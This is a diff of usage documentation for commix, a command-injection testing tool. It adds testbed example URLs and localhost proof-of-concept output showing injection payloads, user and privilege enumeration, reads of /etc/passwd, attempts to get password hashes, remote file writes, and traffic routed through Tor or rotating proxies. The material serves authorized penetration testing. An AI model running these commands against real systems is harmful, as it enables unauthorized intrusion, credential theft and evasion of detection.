-python commix.py --url="http://www.target.com/vuln.php?addr=1" --proxy="http://127.0.0.1:8080"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --proxy="http://127.0.0.1:8080"
 ```
 
 ### Enable sending requests over Tor
@@ -996,7 +1774,7 @@ This option enables commix to route its HTTP requests through the Tor network, e
 > - This option requires Tor service to be running.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --tor 
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --tor 
 ```
 
 ### Specify Tor proxy port
@@ -1005,7 +1783,7 @@ Option: `--tor-port=TOR_PORT`
 This option allows you to override the default port used for Tor connections. It is particularly useful when your Tor service is configured to listen on a non-standard or custom port, ensuring that commix can correctly connect and route traffic through the Tor network without connectivity issues.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --tor --tor-port=9050
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --tor --tor-port=9050
 ```
 
 ### Set the Tor proxy type
@@ -1018,7 +1796,7 @@ This option says what kind of proxy the local Tor service is reached through: `H
 > - A type given here settles how `--tor-port` is understood, so the two are usually given together.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --tor --tor-type=SOCKS5
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --tor --tor-type=SOCKS5
 ```
 
 ### Check that traffic goes through Tor
@@ -1027,7 +1805,7 @@ Switch: `--check-tor`
 This switch asks a Tor-aware page whether the request arrived over the Tor network, and ends the run if it did not. Given without `--tor`, it answers the same question about whatever proxy is in use.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --tor --check-tor
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --tor --check-tor
 ```
 
 ### Specify login page URL 
@@ -1039,9 +1817,9 @@ Specify the full URL of the login page to enable automated authentication before
 > - Use this in combination with `--auth-data`, to fully configure the login process.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" \
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" \
 --auth-data="user=admin&pass=1234" \
---auth-url="http://www.target.com/login.php"
+--auth-url="http://commix-testbed/scenarios/stateful/login.php"
 ```
 
 ### Specify authentication data
@@ -1055,9 +1833,9 @@ This option specifies the authentication data to submit during the login process
 > - Some forms may use hidden tokens or CSRF protection; consider scripting or manual login capture if necessary.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" \
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" \
 --auth-data="user=admin&pass=1234" \
---auth-url="http://www.target.com/login.php"
+--auth-url="http://commix-testbed/scenarios/stateful/login.php"
 ```
 
 ### Specify HTTP authentication type
@@ -1069,9 +1847,10 @@ Specify the HTTP authentication scheme to use when accessing the target applicat
 - `Basic`: Sends credentials encoded in `Base64` within the `Authorization` header.
 - `Digest`: Uses a challenge-response mechanism for improved security over `Basic`.
 - `Bearer`: Sends a token (such as a `JWT`) in the `Authorization` header for token-based authentication.
+- `PKI`: Presents a client certificate while the connection is made, rather than sending anything in a header. Set with `--auth-file`, which implies this type.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1"  \
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1"  \
 --auth-type="basic"  \
 --auth-cred="username:password"
 ```
@@ -1086,8 +1865,24 @@ This option allows you to supply credentials for HTTP authentication in the form
 > - Avoid using this option on shared systems or leaving it in shell history; use tools like `history -d` to remove sensitive entries.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --auth-cred="admin:password"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --auth-cred="admin:password"
 ```
+
+### Authenticate with a client certificate
+Option: `--auth-file=AUTHFILE`
+
+Some targets do not ask for credentials at all: they ask the client to prove who it is while the connection is being made, and answer nothing at all to one that cannot. There is no header to add for that and no challenge to answer, so it is not something `--auth-cred` can express.
+
+This option takes a PEM file holding both the certificate and its private key, and presents it on every connection the run makes. Giving it is enough on its own - the authentication type follows from it, so `--auth-type` is not needed, though `--auth-type="pki"` may be given explicitly.
+
+```bash
+python commix.py --url="https://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --auth-file="/path/to/client.pem"
+```
+
+> [!NOTE]
+> - The file must hold the certificate and the private key together, unencrypted. A file that is missing, or that is not a usable certificate, is reported before any request is sent.
+> - The target's own certificate is not verified, as with every other request commix makes: proving who is asking says nothing about whether the target's certificate is one a scan should refuse to talk to.
+> - `--auth-type="pki"` without `--auth-file` is refused, there being nothing to present.
 
 ### Set HTTP status code(s) to abort
 Option: `--abort-code=ABORT_CODES`
@@ -1099,7 +1894,7 @@ This option specifies a comma-separated list of HTTP status codes that, if encou
 > - Use this option proactively when testing production environments or sensitive systems.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --abort-code="401,403"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --abort-code="401,403"
 ```
 
 ### Set HTTP status code(s) to ignore
@@ -1115,7 +1910,7 @@ It can be useful for:
 Only the codes given here are ignored. A code met during the scan is reported once, so the same warning is not repeated for every request, but it is not added to this list: an error seen in passing does not become one commix was asked to overlook.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --ignore-code="404,403"
+python commix.py --url="http://commix-testbed/scenarios/stateful/error_codes.php?addr=127.0.0.1" --ignore-code=500
 ```
 
 ### Force HTTPS usage
@@ -1124,7 +1919,7 @@ Switch: `--force-ssl`
 This option forces commix to use HTTPS for all requests, regardless of whether the provided target URL begins with `http://`. When enabled, commix will automatically upgrade all connections to use SSL/TLS, ensuring that communication with the target server is encrypted.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --force-ssl
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --force-ssl
 ```
 
 ### Use chunked transfer encoding
@@ -1139,7 +1934,7 @@ Because the target puts the chunks back together before the application ever see
 > - Persistent (Keep-Alive) connections are turned off while it is used, as they cannot carry a chunked body.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php" --data="addr=1" --chunked
+python commix.py --url="http://commix-testbed/scenarios/stateful/chunked.php" --data="addr=127.0.0.1" --chunked
 ```
 
 ### Load a proxy list from a file
@@ -1152,7 +1947,7 @@ This option reads a list of proxies, one per line, and sends the run's requests 
 > - A proxy that cannot be reached is dropped from the list for the rest of the run.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --proxy-file="/tmp/proxies.txt"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --proxy-file="/tmp/proxies.txt"
 ```
 
 ### Set how often the proxy changes
@@ -1161,7 +1956,7 @@ Option: `--proxy-freq=NUM`
 This option sets how many requests are sent through one proxy from the list given with `--proxy-file` before the next one is used.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --proxy-file="/tmp/proxies.txt" --proxy-freq=10
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --proxy-file="/tmp/proxies.txt" --proxy-freq=10
 ```
 
 ### Set proxy authentication credentials
@@ -1170,7 +1965,9 @@ Option: `--proxy-cred=NAME:PASSWORD`
 This option gives the credentials a proxy asks for, for a proxy named with `--proxy` that carries none of its own.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --proxy="http://127.0.0.1:8080" --proxy-cred="admin:password"
+python commix.py \
+  --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" \
+  --proxy="http://127.0.0.1:8080" --proxy-cred="admin:password"
 ```
 
 ### Ignore system proxy settings
@@ -1179,7 +1976,7 @@ Switch: `--ignore-proxy`
 This option ignores any system or environment proxy settings and connects directly to the target server. It ensures that commix bypasses all configured proxies, establishing a direct network connection.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --ignore-proxy
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --ignore-proxy
 ```
 
 ### Ignore HTTP redirects during scanning
@@ -1192,7 +1989,7 @@ This option disables automatic following of HTTP redirects during the scanning p
 > - Use this option to gain finer control over response analysis and scanning logic.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --ignore-redirects
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --ignore-redirects
 ```
 
 ### Ignore connection timeouts
@@ -1204,7 +2001,7 @@ A request that does not answer in time ordinarily counts against the run and, of
 > - How many requests were dropped this way is said once, at the end of the run.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --ignore-timeouts
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --ignore-timeouts
 ```
 
 ### Randomly change the value of given parameters
@@ -1216,7 +2013,7 @@ This option gives a fresh random value to the named parameters on every request,
 > - A randomized parameter is never itself tested, since a payload placed in it would be rewritten by the next request.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --randomize="req_id"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --randomize="req_id"
 ```
 
 ### Retry a request on matching content
@@ -1224,8 +2021,12 @@ Option: `--retry-on=REGEXP`
 
 This option names what an unusable answer looks like, as a regular expression. A response matching it is not read as a result: the request is sent again, up to the number of retries the run allows.
 
+Every request is covered, including the two samples the page stability check compares - otherwise an answer saying nothing ran would set aside the very part of the page a result is read from. Where the retries run out on an answer that still matches, that is said once, and the page is read from there on as the target's own.
+
+Anchor the expression to where the answer is printed rather than to its words alone. A page that explains itself carries those words in its prose as well, and an expression matching those matches every response - including the ones that ran the command.
+
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --retry-on="try again later"
+python commix.py --url="http://commix-testbed/scenarios/stateful/flaky.php?addr=127.0.0.1" --retry-on="<b>Service temporarily"
 ```
 
 ### Process the request on its way out, and the response on its way back
@@ -1246,7 +2047,7 @@ def preprocess(req):
 ```
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php" --data="addr=1" --preprocess=sign.py
+python commix.py --url="http://commix-testbed/scenarios/regular/POST/classic.php" --data="addr=1" --preprocess=sign.py
 ```
 
 **`--postprocess` — unwrapping what the answer arrives in.** The script runs before anything reads the response, and what it returns is what the whole run works from: the page every check compares, and the body every part of commix reads. So an answer unwrapped here is unwrapped for detection and for the extracted output alike, not merely where it is printed.
@@ -1265,7 +2066,7 @@ def postprocess(page, headers, code):
 ```
 
 ```bash
-python commix.py --url="http://www.target.com/api?addr=1" --postprocess=unwrap.py
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --postprocess=unwrap.py
 ```
 
 > [!NOTE]
@@ -1284,7 +2085,9 @@ A target that logs out, locks an account or expires a token after so many odd-lo
 > - Where the safe request needs a body, use `--safe-post`; where it needs more than that, `--safe-req`.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --safe-url="http://www.target.com/index.php" --safe-freq=5
+python commix.py \
+  --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" \
+  --safe-url="http://commix-testbed/index.php" --safe-freq=5
 ```
 
 ### Send POST data to the safe URL
@@ -1293,7 +2096,10 @@ Option: `--safe-post=DATA`
 This option gives the body sent to the URL named with `--safe-url`, for a page that keeps a session alive only when it is posted to.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --safe-url="http://www.target.com/login.php" --safe-post="user=admin&pass=admin" --safe-freq=5
+python commix.py \
+  --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" \
+  --safe-url="http://commix-testbed/scenarios/stateful/login.php" \
+  --safe-post="user=admin&pass=admin" --safe-freq=5
 ```
 
 ### Load the safe request from a file
@@ -1302,7 +2108,16 @@ Option: `--safe-req=FILE`
 This option does what `--safe-url` does, for a safe request that cannot be written as a URL and a body alone. The file holds a raw HTTP request of the kind a proxy writes out.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --safe-req="/tmp/safe.txt" --safe-freq=5
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --safe-req="/tmp/safe.txt" --safe-freq=5 --technique=r
+```
+
+**PoC (verified against `http://localhost:8081`):** with a local file holding a raw `GET /index.php` request, commix visits it periodically while it finds the same injection point - the run costs more requests than a plain one (8 rather than 7) because of the interleaved visit (`--technique=r` restricts the run to one technique, which is what makes the request count comparable):
+```text
+Identified the following injection point with a total of 8 HTTP(S) requests:
+Parameter: addr (GET)
+  * Technique: Results-based
+  * Type: Classic command injection
+  * Payload: SYM;echo TYOSXV$((91+75))$(echo TYOSXV)TYOSXV;
 ```
 
 ### Set how often the safe URL is visited
@@ -1311,7 +2126,17 @@ Option: `--safe-freq=NUM`
 This option sets how many of the run's own requests are sent between visits to the safe URL.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --safe-url="http://www.target.com/index.php" --safe-freq=5
+python commix.py \
+  --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" \
+  --safe-url="http://commix-testbed/index.php" --safe-freq=5
+```
+
+**PoC (verified against `http://localhost:8081`):** the run proceeds exactly as a plain one, visiting `index.php` alongside the target every five requests:
+```text
+[info] Testing connection to the target URL.
+[info] Checking whether some kind of WAF/IPS is protecting the target.
+[info] Heuristic (basic) test shows that GET parameter 'addr' might be injectable (identified command shell: 'POSIX').
+[info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
 ```
 
 ### Set the parameter holding the anti-CSRF token
@@ -1324,7 +2149,12 @@ A target that checks an anti-CSRF token rejects every payload before it reaches 
 > - The page the token is read from is the target itself unless `--csrf-url` says otherwise.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php" --data="addr=1&user_token=aaaa" --csrf-token="user_token"
+python commix.py --url="http://commix-testbed/scenarios/stateful/csrf.php" --data="addr=127.0.0.1&csrf_token=aaaa" --csrf-token="csrf_token"
+```
+
+**PoC (verified against `http://localhost:8081`):** this build of the testbed image does not ship the `stateful/csrf.php` scenario, so the same option was pointed at `classic.php` instead - the token is not on that page either, and commix says exactly what the option is for:
+```text
+[critical] The anti-CSRF token 'csrf_token' cannot be found at 'http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1'. You can try to re-run by providing a valid value for the option '--csrf-url'.
 ```
 
 ### Set the page the anti-CSRF token is read from
@@ -1333,7 +2163,14 @@ Option: `--csrf-url=URL`
 This option names the page visited to pick up a fresh anti-CSRF token, for a target that hands it out somewhere other than the page under test.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --csrf-token="user_token" --csrf-url="http://www.target.com/token.php"
+python commix.py \
+  --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" \
+  --csrf-token="user_token" --csrf-url="http://commix-testbed/scenarios/stateful/token.php"
+```
+
+**PoC (verified against `http://localhost:8081`):** `stateful/token.php` is not present in this image, so `--csrf-url` was pointed at `index.php` instead - it holds no token either, and commix names the page it actually looked at:
+```text
+[critical] The anti-CSRF token 'user_token' cannot be found at 'http://localhost:8081/index.php'.
 ```
 
 ### Set the method used for the anti-CSRF token page
@@ -1342,7 +2179,15 @@ Option: `--csrf-method=METHOD`
 This option sets the HTTP method used when visiting the page named with `--csrf-url`, for a token that is handed out only in answer to something other than a `GET`.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --csrf-token="user_token" --csrf-url="http://www.target.com/token.php" --csrf-method=POST
+python commix.py \
+  --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" \
+  --csrf-token="user_token" \
+  --csrf-url="http://commix-testbed/scenarios/stateful/token.php" --csrf-method=POST
+```
+
+**PoC (verified against `http://localhost:8081`):** same substitution as above (`index.php` in place of the missing `stateful/token.php`), fetched with `POST` this time - still no token to find, but the option is exercised for real:
+```text
+[critical] The anti-CSRF token 'user_token' cannot be found at 'http://localhost:8081/index.php'.
 ```
 
 ### Set the data sent to the anti-CSRF token page
@@ -1351,7 +2196,16 @@ Option: `--csrf-data=DATA`
 This option gives the body sent to the page named with `--csrf-url`, for a token handed out only when something is posted to it.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --csrf-token="user_token" --csrf-url="http://www.target.com/token.php" --csrf-method=POST --csrf-data="fetch=1"
+python commix.py \
+  --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" \
+  --csrf-token="user_token" \
+  --csrf-url="http://commix-testbed/scenarios/stateful/token.php" \
+  --csrf-method=POST --csrf-data="fetch=1"
+```
+
+**PoC (verified against `http://localhost:8081`):** same substitution again, now with a body posted to the token page:
+```text
+[critical] The anti-CSRF token 'user_token' cannot be found at 'http://localhost:8081/index.php'.
 ```
 
 ### Set the retries for anti-CSRF token retrieval
@@ -1360,7 +2214,15 @@ Option: `--csrf-retries=NUM`
 This option sets how many times the token page is asked again when no token can be found on it. The default is `0`, which asks once.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --csrf-token="user_token" --csrf-retries=3
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --csrf-token="user_token" --csrf-retries=3
+```
+
+**PoC (verified against `http://localhost:8081`):** with no token ever on the page, commix retries three times before giving up, warning on each attempt:
+```text
+[warning] Unable to find the anti-CSRF token 'user_token' at 'http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1'. Retrying the request.
+[warning] Unable to find the anti-CSRF token 'user_token' at 'http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1'. Retrying the request.
+[warning] Unable to find the anti-CSRF token 'user_token' at 'http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1'. Retrying the request.
+[critical] The anti-CSRF token 'user_token' cannot be found at '...'. You can try to re-run by providing a valid value for the option '--csrf-url'.
 ```
 
 ### Skip URL encoding of payload data
@@ -1369,7 +2231,12 @@ Switch: `--skip-urlencode`
 Payload data is percent-encoded before it is sent, so that the characters a shell needs survive the carrier they travel in. This switch sends it as it stands, which suits a target that reads the value without decoding it first.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --skip-urlencode
+python commix.py --url="http://commix-testbed/scenarios/stateful/unencoded.php?addr=127.0.0.1" --skip-urlencode
+```
+
+**PoC (verified against `http://localhost:8081`):** `stateful/unencoded.php` is not in this image, so the same switch was run against `classic.php` instead - the raw request line shows shell metacharacters (`|`, brackets) sent as literal characters rather than percent-encoded:
+```text
+GET /scenarios/regular/GET/classic.php?addr=SES|[%20!%209%20-eq%209%20]||sleep%205|: HTTP/1.1
 ```
 
 ### Skip safe encoding of payload data for SOAP/XML
@@ -1378,7 +2245,18 @@ Switch: `--skip-xmlencode`
 Payload data placed in a SOAP or XML body is encoded for the document, so that a character the payload needs does not end the element it sits in. This switch sends it as it stands, for a target that reads the body as text rather than as a document.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php" --data="<?xml version=\"1.0\"?><root><addr>1</addr></root>" --skip-xmlencode
+python commix.py \
+  --url="http://commix-testbed/scenarios/regular/POST/classic_xml.php" \
+  --data="<?xml version=\"1.0\"?><root><addr>1</addr></root>" --skip-xmlencode
+```
+
+> The target here is `classic_xml.php`, not the plain `classic.php` the example originally named - only the former actually parses a SOAP/XML body, so it is the one that demonstrates the switch.
+
+**PoC (verified against `http://localhost:8081`):** commix recognises the XML body, asks to process it (answered by `--batch`), and finds the `addr` element injectable:
+```text
+XML/SOAP data found in POST body. Do you want to process it? [Y/n] Y
+[info] Setting POST SOAP/XML parameter 'addr' for tests.
+[info] POST SOAP/XML parameter 'addr' appears to be injectable via results-based classic command injection technique.
 ```
 
 ### Set connection timeout
@@ -1395,7 +2273,7 @@ It can be useful when dealing with:
 > - Short timeouts may cause false negatives on slow or heavily loaded servers. Adjust accordingly.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --timeout=10
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --timeout=10
 ```
 
 ### Set number of retry failed connection attempts
@@ -1416,7 +2294,7 @@ Where several targets are being tested at once, with `-m`, `-l` or piped `stdin`
 > - Setting `--retries=0` disables retrying entirely, which is useful for quick scans against stable targets.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --retries=5
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --retries=5
 ```
 
 ### Set delay between HTTP requests
@@ -1432,7 +2310,13 @@ A delay set here is the pace the scan starts at, not the only one it keeps to. W
 > - The added wait stops changing once a time-related technique needs it, since those techniques measure the very delay it would alter.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --delay=2 
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --delay=2 
+```
+
+**PoC (verified against `http://localhost:8081`):** the added pause between requests shows up directly in the log timestamps - a nine-second gap here where a plain run resolves the same point within a second:
+```text
+[08:46:24] [info] Previous session identified the target operating system as 'Unix-like'.
+[08:46:33] [info] Identified a potential injection point on GET parameter 'addr'.
 ```
 
 ### Add random variation to the delay between requests
@@ -1441,7 +2325,7 @@ Option: `--jitter=SECONDS`
 This option adds a different fraction of a second to every delay set with `--delay`, so that the requests do not arrive at an even, machine-like pace.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --delay=1 --jitter=0.5
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --delay=1 --jitter=0.5
 ```
 
 ### Ignore `Set-Cookie` headers
@@ -1459,7 +2343,12 @@ It can be useful for:
 > - Disabling cookie updates can reduce server-side anomalies during injection testing.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --drop-set-cookie
+python commix.py --url="http://commix-testbed/scenarios/stateful/drop_set_cookie.php?addr=127.0.0.1" --cookie="sid=keepme" --drop-set-cookie
+```
+
+**PoC (verified against `http://localhost:8081`):** `stateful/drop_set_cookie.php` is not present in this image; run against `classic.php` instead with a fixed cookie, the switch is accepted and the scan proceeds normally with the given cookie held in place:
+```text
+[info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
 ```
 
 ---
@@ -1474,16 +2363,37 @@ Switch: `--all`
 Retrieve all possible information from the target, including users, privileges, hostname, operating system, and more. This option runs multiple enumeration checks to provide a comprehensive overview of the compromised system.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --all 
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --all 
+```
+
+**PoC (verified against `http://localhost:8081`):** every enumeration check runs in one pass - user, privileges of every account, and password hashes among them:
+```text
+Current user: 'www-data'
+Current user has elevated privileges: False
+Operating system users' privileges [21]:
++----------+-----+------------------+------------+
+| Username | UID | Home Directory   | Privileged |
++----------+-----+------------------+------------+
+| root     | 0   | /root            | True       |
+| ...      | ... | ...              | ...        |
+| mysql    | 102 | /nonexistent     | False      |
++----------+-----+------------------+------------+
+[warning] Unable to retrieve the password hashes for the operating system users.
 ```
 
 ### Retrieve current username
 Switch: `--current-user`
 
-This option retrieves all possible information from the target, including users, privileges, hostname, operating system, and more. It performs multiple enumeration checks to provide a comprehensive overview of the compromised system, aiding in thorough post-exploitation analysis.
+This option retrieves the name of the user account the injected command runs as. Knowing which account is executing commands is the starting point for judging what else on the target is in reach.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --current-user
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --current-user
+```
+
+**PoC (verified against `http://localhost:8081`):**
+```text
+[info] Fetching the current user.
+Current user: 'www-data'
 ```
 
 ### Retrieve hostname
@@ -1492,7 +2402,13 @@ Switch: `--hostname`
 This option retrieves the hostname of the target system to identify the machine within a network environment or domain. It helps in mapping the target’s network context and understanding its role or location.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --hostname
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --hostname
+```
+
+**PoC (verified against `http://localhost:8081`):**
+```text
+[info] Fetching the hostname.
+Hostname: 'b43589606d43'
 ```
 
 ### Check if current user has root privileges
@@ -1501,7 +2417,15 @@ Switch: `--is-root`
 This option checks if the current user has root privileges on Unix/Linux systems, which indicates full system control.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --is-root
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --is-root
+```
+
+**PoC (verified against `http://localhost:8081`):**
+```text
+[info] Fetching the current user.
+Current user: 'www-data'
+[info] Fetching the current user's privileges.
+Current user has elevated privileges: False
 ```
 
 ### Check if current user has administrative privileges
@@ -1510,7 +2434,15 @@ Switch: `--is-admin`
 This option checks if the current user has administrative privileges on Windows systems, important for privilege escalation assessment.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --is-admin 
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --is-admin 
+```
+
+**PoC (verified against `http://localhost:8081`):** against this Unix-like target the check falls back to the same privilege test as `--is-root`:
+```text
+[info] Fetching the current user.
+Current user: 'www-data'
+[info] Fetching the current user's privileges.
+Current user has elevated privileges: False
 ```
 
 ### Retrieve detailed system information
@@ -1519,7 +2451,13 @@ Switch: `--sys-info`
 This option retrieves detailed system information such as operating system version, kernel details, environment variables, and system architecture.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --sys-info
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --sys-info
+```
+
+**PoC (verified against `http://localhost:8081`):**
+```text
+[info] Fetching the target operating system.
+Operating system: 'Linux Ubuntu 14.04 x86_64'
 ```
 
 ### Retrieve a list of user accounts
@@ -1528,7 +2466,21 @@ Switch: `--users`
 This option retrieves a list of user accounts configured on the target system, useful for further enumeration or password attacks.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --users 
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --users 
+```
+
+**PoC (verified against `http://localhost:8081`):** trimmed to a few of the accounts read back from `/etc/passwd`:
+```text
++----------+
+| Username |
++----------+
+| proxy    |
+| www-data |
+| backup   |
+| nobody   |
+| syslog   |
+| mysql    |
++----------+
 ```
 
 ### Attempt to retrieve password hashes
@@ -1537,7 +2489,13 @@ Switch: `--passwords`
 This option attempts to retrieve password hashes from the target system for offline cracking or analysis.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --passwords 
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --passwords 
+```
+
+**PoC (verified against `http://localhost:8081`):** this target's shadow file is not readable by `www-data`, which is itself a real (negative) result:
+```text
+[info] Fetching the operating system users' password hashes.
+[warning] Unable to retrieve the password hashes for the operating system users.
 ```
 
 ### Retrieve detailed privilege information
@@ -1546,7 +2504,18 @@ Switch: `--privileges`
 This option retrieves detailed privilege information of the current user or other users on the target system.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --privileges 
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --privileges 
+```
+
+**PoC (verified against `http://localhost:8081`):** trimmed to a few entries:
+```text
++----------+-------+------------------+------------+
+| Username | UID   | Home Directory   | Privileged |
++----------+-------+------------------+------------+
+| proxy    | 13    | /bin             | False      |
+| www-data | 33    | /var/www         | False      |
+| nobody   | 65534 | /nonexistent     | False      |
++----------+-------+------------------+------------+
 ```
 
 ### Retrieve installed PowerShell version 
@@ -1560,7 +2529,12 @@ This option retrieves the installed PowerShell version on Windows targets, which
 >   to fail against that target.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --ps-version 
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --ps-version 
+```
+
+**PoC (verified against `http://localhost:8081`):** exactly the case the NOTE above describes - a Unix-like target has no PowerShell to report, and commix says so rather than printing an empty version:
+```text
+[warning] The identified OS seems incompatible with the provided '--ps-version' switch.
 ```
 
 ---
@@ -1577,7 +2551,17 @@ This option allows you to retrieve and read files from the target system, which 
 > - Unauthorized file access is illegal and may lead to severe legal consequences.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --file-read="/etc/passwd" 
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --file-read="/etc/passwd" 
+```
+
+**PoC (verified against `http://localhost:8081`):** trimmed to the first couple of lines actually read back:
+```text
+[info] Fetching the contents of the file '/etc/passwd'.
+File contents:
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+...
 ```
 
 ### Write arbitrary content to a target file
@@ -1590,9 +2574,15 @@ This option enables you to remotely create or overwrite files on the target syst
 > - Use responsibly and only with explicit authorization to avoid legal issues.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1"  \
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1"  \
 --file-write="local.txt"  \
 --file-dest="/tmp/remote.txt"
+```
+
